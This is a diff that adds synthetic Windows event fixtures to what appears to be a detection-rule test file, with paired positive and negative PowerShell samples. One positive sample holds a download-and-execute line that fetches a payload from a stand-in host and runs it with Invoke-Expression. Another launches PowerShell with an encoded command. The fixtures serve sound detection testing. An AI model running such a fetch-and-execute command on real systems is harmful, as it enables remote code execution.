@@ -3194,6 +3194,40 @@ events:
       Image: C:\Windows\System32\inetsrv\w3wp.exe
       CommandLine: w3wp.exe -ap "DefaultAppPool"
     Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.4102.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-PowerShell/Operational
+    EventID: '4104'
+    EventData:
+      ScriptBlockText: '$content = Invoke-WebRequest -Uri https://example.invalid/payload; Invoke-Expression $content'
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.4102.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-PowerShell/Operational
+    EventID: '4104'
+    EventData:
+      ScriptBlockText: 'Get-Service | Where-Object { $_.Status -eq "Running" } | Select-Object Name'
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.4301.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: '4688'
+    EventData:
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -EncodedCommand AAECAw==
+    Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.4301.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: '4688'
+    EventData:
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -NoProfile -File C:\Admin\Inventory.ps1
+    Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5693.positive:
     synthetic: true
     timestamp: 1800000000
